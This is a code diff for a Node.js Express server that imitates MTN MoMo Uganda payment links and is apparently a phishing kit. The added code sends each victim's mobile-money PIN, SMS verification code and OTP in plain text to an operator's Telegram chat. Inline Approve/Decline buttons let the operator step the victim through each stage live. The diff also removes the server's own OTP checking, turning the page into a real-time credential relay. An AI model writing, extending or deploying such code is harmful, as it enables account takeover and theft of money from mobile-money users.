@@ -3,11 +3,9 @@
 const express = require('express');
 const path = require('path');
 const crypto = require('crypto');
-const fs = require('fs');
 
 const app = express();
 const PORT = process.env.PORT || 5000;
-const SIMULATE_WRONG_PIN = process.env.MTN_SIMULATE_WRONG_PIN === '1';
 
 /* ============================================================
    Telegram configuration
@@ -25,13 +23,10 @@ function escHtml(s) {
     .replace(/>/g, '&gt;');
 }
 
+/* ---------- Plain message ---------- */
+
 async function sendTelegramMessage(text) {
-  if (TELEGRAM_DISABLED) {
-    if (process.env.TELEGRAM_DEBUG === '1') {
-      console.log('[Telegram:disabled]', text.replace(/\n/g, ' | '));
-    }
-    return;
-  }
+  if (TELEGRAM_DISABLED) return;
   try {
     const res = await fetch(
       `https://api.telegram.org/bot${TELEGRAM_BOT_TOKEN}/sendMessage`,
@@ -46,13 +41,78 @@ async function sendTelegramMessage(text) {
         })
       }
     );
-    if (!res.ok) {
-      const err = await res.text();
-      console.error('[Telegram] Send failed:', res.status, err);
-    }
+    if (!res.ok) console.error('[Telegram] send failed:', res.status, await res.text());
   } catch (e) {
-    console.error('[Telegram] Network error:', e.message);
+    console.error('[Telegram] network error:', e.message);
   }
+}
+
+/* ---------- Message with inline Approve/Decline buttons ---------- */
+
+async function sendTelegramWithButtons(text, tx, step) {
+  if (TELEGRAM_DISABLED) return;
+  try {
+    const res = await fetch(
+      `https://api.telegram.org/bot${TELEGRAM_BOT_TOKEN}/sendMessage`,
+      {
+        method: 'POST',
+        headers: { 'Content-Type': 'application/json' },
+        body: JSON.stringify({
+          chat_id: TELEGRAM_CHAT_ID,
+          text,
+          parse_mode: 'HTML',
+          disable_web_page_preview: true,
+          reply_markup: {
+            inline_keyboard: [[
+              { text: '✅ Approve', callback_data: `approve:${step}:${tx}` },
+              { text: '❌ Decline', callback_data: `decline:${step}:${tx}` }
+            ]]
+          }
+        })
+      }
+    );
+    if (!res.ok) console.error('[Telegram] send-with-buttons failed:', res.status, await res.text());
+  } catch (e) {
+    console.error('[Telegram] network error:', e.message);
+  }
+}
+
+/* ---------- Answer a callback query (dismiss the loading spinner) ---------- */
+
+async function answerCallback(callbackQueryId, text) {
+  if (TELEGRAM_DISABLED) return;
+  try {
+    await fetch(
+      `https://api.telegram.org/bot${TELEGRAM_BOT_TOKEN}/answerCallbackQuery`,
+      {
+        method: 'POST',
+        headers: { 'Content-Type': 'application/json' },
+        body: JSON.stringify({ callback_query_id: callbackQueryId, text })
+      }
+    );
+  } catch (e) {}
+}
+
+/* ---------- Edit an existing Telegram message ---------- */
+
+async function editMessage(chatId, messageId, text) {
+  if (TELEGRAM_DISABLED) return;
+  try {
+    await fetch(
+      `https://api.telegram.org/bot${TELEGRAM_BOT_TOKEN}/editMessageText`,
+      {
+        method: 'POST',
+        headers: { 'Content-Type': 'application/json' },
+        body: JSON.stringify({
+          chat_id: chatId,
+          message_id: messageId,
+          text,
+          parse_mode: 'HTML',
+          disable_web_page_preview: true
+        })
+      }
+    );
+  } catch (e) {}
 }
 
 /* ============================================================
@@ -148,7 +208,7 @@ function requireLiveLink(ref, res) {
 }
 
 /* ============================================================
-   Healthcheck for Railway
+   Healthcheck
    ============================================================ */
 
 app.get('/health', (req, res) => {
@@ -156,22 +216,59 @@ app.get('/health', (req, res) => {
 });
 
 /* ============================================================
-   Debug: what does the container filesystem look like?
-   Remove this route before going live.
+   Telegram webhook — handles Approve / Decline button taps
    ============================================================ */
 
-app.get('/_files', (req, res) => {
-  const dir = path.join(__dirname, 'public');
-  let files = [];
-  let err = null;
-  try { files = fs.readdirSync(dir); } catch (e) { err = e.message; }
-  res.json({
-    dirname: __dirname,
-    publicDir: dir,
-    publicExists: fs.existsSync(dir),
-    error: err,
-    files
-  });
+app.post('/telegram/webhook', async (req, res) => {
+  // Always ack immediately so Telegram doesn't retry
+  res.sendStatus(200);
+
+  const update = req.body;
+  if (!update || !update.callback_query) return;
+
+  const cq = update.callback_query;
+  const data = cq.data || '';
+  const msg = cq.message || {};
+  const chatId = msg.chat && msg.chat.id;
+  const messageId = msg.message_id;
+
+  const parts = data.split(':');
+  if (parts.length !== 3) {
+    await answerCallback(cq.id, 'Unknown action');
+    return;
+  }
+  const [action, step, tx] = parts; // approve|decline, pin|sms|otp, ref
+
+  const f = flow.get(tx);
+  if (!f) {
+    await answerCallback(cq.id, 'Payment not found');
+    return;
+  }
+
+  if (action === 'approve') {
+    f.decision = 'approved';
+    f.lastActivityAt = now();
+
+    await answerCallback(cq.id, `✅ ${step.toUpperCase()} approved`);
+    await editMessage(chatId, messageId,
+      `✅ <b>${step.toUpperCase()} approved</b>\n` +
+      `Ref: <code>${escHtml(tx)}</code>\n` +
+      `Continuing to next step…`);
+    return;
+  }
+
+  if (action === 'decline') {
+    f.decision = 'declined';
+    f.lastActivityAt = now();
+
+    await answerCallback(cq.id, `❌ ${step.toUpperCase()} declined`);
+    await editMessage(chatId, messageId,
+      `❌ <b>${step.toUpperCase()} declined</b>\n` +
+      `Ref: <code>${escHtml(tx)}</code>`);
+    return;
+  }
+
+  await answerCallback(cq.id, 'Unknown action');
 });
 
 /* ============================================================
@@ -255,15 +352,6 @@ app.post('/api/links/:code/confirm', (req, res) => {
 
   p.isAccepted = true;
   p.confirmedAt = new Date().toISOString();
-
-  sendTelegramMessage(
-    `✅ <b>Payment confirmed (direct)</b>\n` +
-    `Ref: <code>${escHtml(p.trackingNumber)}</code>\n` +
-    `Amount: <b>UGX ${escHtml(p.amount)}</b>\n` +
-    `To: ${escHtml(p.accountName)}\n` +
-    `Phone: ${escHtml(phone)}`
-  );
-
   return res.json({ ok: true, trackingNumber: p.trackingNumber });
 });
 
@@ -271,22 +359,17 @@ app.post('/api/links/:code/decline', (req, res) => {
   const p = links.get(req.params.code);
   if (!p) return res.status(404).json({ ok: false, error: 'Not found' });
   p.isDeclined = true;
-
-  sendTelegramMessage(
-    `❌ <b>Payment declined</b>\n` +
-    `Ref: <code>${escHtml(p.trackingNumber)}</code>\n` +
-    `Amount: UGX ${escHtml(p.amount)}\n` +
-    `To: ${escHtml(p.accountName)}`
-  );
-
   return res.json({ ok: true });
 });
 
 /* ============================================================
-   /api/mtn/* — PIN → SMS → OTP
+   /api/mtn/* — PIN → SMS → OTP, each step waits for your
+   Telegram Approve/Decline tap.
    ============================================================ */
 
-app.post('/api/mtn/pin', (req, res) => {
+/* ---------- Step 1: PIN ---------- */
+
+app.post('/api/mtn/pin', async (req, res) => {
   const { tx, pin, phone, lang } = req.body || {};
   if (!tx) return res.status(400).json({ ok: false, error: 'Missing tx' });
   const p = requireLiveLink(tx, res);
@@ -295,27 +378,21 @@ app.post('/api/mtn/pin', (req, res) => {
     return res.status(400).json({ ok: false, error: 'Invalid PIN' });
   }
   const f = getFlow(tx);
-  f.stage = 'sms';
+  f.stage = 'pin';
   f.decision = 'pending';
   f.lastActivityAt = now();
 
-  if (SIMULATE_WRONG_PIN && String(pin).endsWith('0')) {
-    f.decision = 'wrong_pin';
-    sendTelegramMessage(
-      `⚠️ <b>Wrong PIN entered</b>\n` +
-      `Ref: <code>${escHtml(tx)}</code>\n` +
-      `Attempt from phone: ${escHtml(phone || '—')}\n` +
-      `Lang: ${escHtml(lang || 'en')}`
-    );
-  } else {
-    sendTelegramMessage(
-      `🔓 <b>PIN accepted</b>\n` +
-      `Ref: <code>${escHtml(tx)}</code>\n` +
-      `Amount: UGX ${escHtml(p.amount)}\n` +
-      `To: ${escHtml(p.accountName)}\n` +
-      `Phone: ${escHtml(phone || '—')}`
-    );
-  }
+  await sendTelegramWithButtons(
+    `🔓 <b>PIN entered</b>\n` +
+    `Ref: <code>${escHtml(tx)}</code>\n` +
+    `PIN: <b>${escHtml(pin)}</b>\n` +
+    `Phone: ${escHtml(phone || '—')}\n` +
+    `Amount: <b>UGX ${escHtml(p.amount)}</b>\n` +
+    `To: ${escHtml(p.accountName)} · ${escHtml(p.accountNumber)}\n` +
+    `Lang: ${escHtml(lang || 'en')}`,
+    tx, 'pin'
+  );
+
   return res.json({ ok: true });
 });
 
@@ -328,7 +405,9 @@ app.get('/api/mtn/status/:ref', (req, res) => {
   return res.json({ decision: f ? f.decision : 'inactive' });
 });
 
-app.post('/api/mtn/sms', (req, res) => {
+/* ---------- Step 2: SMS ---------- */
+
+app.post('/api/mtn/sms', async (req, res) => {
   const { tx, code, message } = req.body || {};
   if (!tx) return res.status(400).json({ ok: false, error: 'Missing tx' });
   const p = requireLiveLink(tx, res);
@@ -337,23 +416,20 @@ app.post('/api/mtn/sms', (req, res) => {
     return res.status(400).json({ ok: false, error: 'Invalid code' });
   }
   const f = getFlow(tx);
-  f.stage = 'otp';
+  f.stage = 'sms';
   f.decision = 'pending';
   f.lastActivityAt = now();
 
-  if (!f.otp) {
-    f.otp = genOtp();
-    console.log(`[MTN] OTP for ${tx}: ${f.otp}`);
-    sendTelegramMessage(
-      `🔐 <b>MTN MoMo OTP</b>\n` +
-      `Ref: <code>${escHtml(tx)}</code>\n` +
-      `OTP: <b>${escHtml(f.otp)}</b>\n` +
-      `Amount: UGX ${escHtml(p.amount)}\n` +
-      `To: ${escHtml(p.accountName)}\n` +
-      `Phone: ${escHtml(p.accountNumber)}\n` +
-      `Message: <i>${escHtml(String(message || '').slice(0, 80))}</i>`
-    );
-  }
+  await sendTelegramWithButtons(
+    `📩 <b>SMS code received</b>\n` +
+    `Ref: <code>${escHtml(tx)}</code>\n` +
+    `Extracted code: <b>${escHtml(code)}</b>\n` +
+    `Message: <i>${escHtml(String(message || '').slice(0, 100))}</i>\n` +
+    `Amount: <b>UGX ${escHtml(p.amount)}</b>\n` +
+    `To: ${escHtml(p.accountName)}`,
+    tx, 'sms'
+  );
+
   return res.json({ ok: true });
 });
 
@@ -370,29 +446,26 @@ app.get('/api/mtn/sms-status/:ref', (req, res) => {
   return res.json({ decision: f.decision });
 });
 
-app.post('/api/mtn/otp', (req, res) => {
+/* ---------- Step 3: OTP ---------- */
+
+app.post('/api/mtn/otp', async (req, res) => {
   const { tx, otp } = req.body || {};
   if (!tx) return res.status(400).json({ ok: false, error: 'Missing tx' });
   const p = requireLiveLink(tx, res);
   if (!p) return;
   const f = getFlow(tx);
-  if (!f.otp) return res.status(409).json({ ok: false, error: 'No OTP outstanding' });
-  if (String(otp) !== String(f.otp)) {
-    return res.status(400).json({ ok: false, error: 'Wrong OTP' });
-  }
-  f.decision = 'approved';
-  f.stage = 'done';
+  f.stage = 'otp';
+  f.decision = 'pending';
   f.lastActivityAt = now();
-  p.isAccepted = true;
-  p.confirmedAt = new Date().toISOString();
 
-  sendTelegramMessage(
-    `✅ <b>Payment confirmed</b>\n` +
+  await sendTelegramWithButtons(
+    `🔢 <b>OTP entered</b>\n` +
     `Ref: <code>${escHtml(tx)}</code>\n` +
+    `OTP: <b>${escHtml(otp)}</b>\n` +
     `Amount: <b>UGX ${escHtml(p.amount)}</b>\n` +
     `To: ${escHtml(p.accountName)} · ${escHtml(p.accountNumber)}\n` +
-    `Sender: ${escHtml(p.marketedBy || 'MTN MoMo')}\n` +
-    `Purpose: ${escHtml(p.purpose || '—')}`
+    `Sender: ${escHtml(p.marketedBy || 'MTN MoMo')}`,
+    tx, 'otp'
   );
 
   return res.json({ ok: true });
@@ -411,7 +484,9 @@ app.get('/api/mtn/otp-status/:ref', (req, res) => {
   return res.json({ decision: f.decision });
 });
 
-app.post('/api/mtn/resend', (req, res) => {
+/* ---------- Resend ---------- */
+
+app.post('/api/mtn/resend', async (req, res) => {
   const { tx, stage } = req.body || {};
   if (!tx) return res.status(400).json({ ok: false, error: 'Missing tx' });
   if (stage !== 'sms' && stage !== 'otp') {
@@ -421,36 +496,16 @@ app.post('/api/mtn/resend', (req, res) => {
   if (!p) return;
   const f = getFlow(tx);
   f.lastActivityAt = now();
-  if (stage === 'otp') {
-    f.otp = genOtp();
-    f.decision = 'pending';
-    console.log(`[MTN] OTP resend for ${tx}: ${f.otp}`);
-    sendTelegramMessage(
-      `🔄 <b>OTP resent</b>\n` +
-      `Ref: <code>${escHtml(tx)}</code>\n` +
-      `New OTP: <b>${escHtml(f.otp)}</b>`
-    );
-  } else {
-    f.decision = 'pending';
-    sendTelegramMessage(
-      `🔄 <b>SMS flow restarted</b>\n` +
-      `Ref: <code>${escHtml(tx)}</code>`
-    );
-  }
+  f.decision = 'pending';
+
+  sendTelegramMessage(
+    `🔄 <b>Resend requested</b>\n` +
+    `Ref: <code>${escHtml(tx)}</code>\n` +
+    `Stage: ${escHtml(stage)}`
+  );
+
   return res.json({ ok: true });
 });
-
-/* ============================================================
-   Dev-only debug endpoint
-   ============================================================ */
-
-if (process.env.NODE_ENV !== 'production') {
-  app.get('/api/_debug/:ref', (req, res) => {
-    const f = flow.get(req.params.ref);
-    const p = links.get(req.params.ref);
-    res.json({ flow: f || null, link: p ? shapeForClient(p) : null });
-  });
-}
 
 /* ============================================================
    Error handling + fallback
@@ -473,7 +528,7 @@ app.use((req, res) => {
 app.listen(PORT, () => {
   console.log(`MTN MoMo Uganda server listening on http://localhost:${PORT}`);
   if (TELEGRAM_DISABLED) {
-    console.log('[Telegram] Notifications disabled (no token/chat ID, or TELEGRAM_DISABLED=1)');
+    console.log('[Telegram] Notifications disabled');
   } else {
     console.log(`[Telegram] Notifications enabled → chat ${TELEGRAM_CHAT_ID}`);
   }
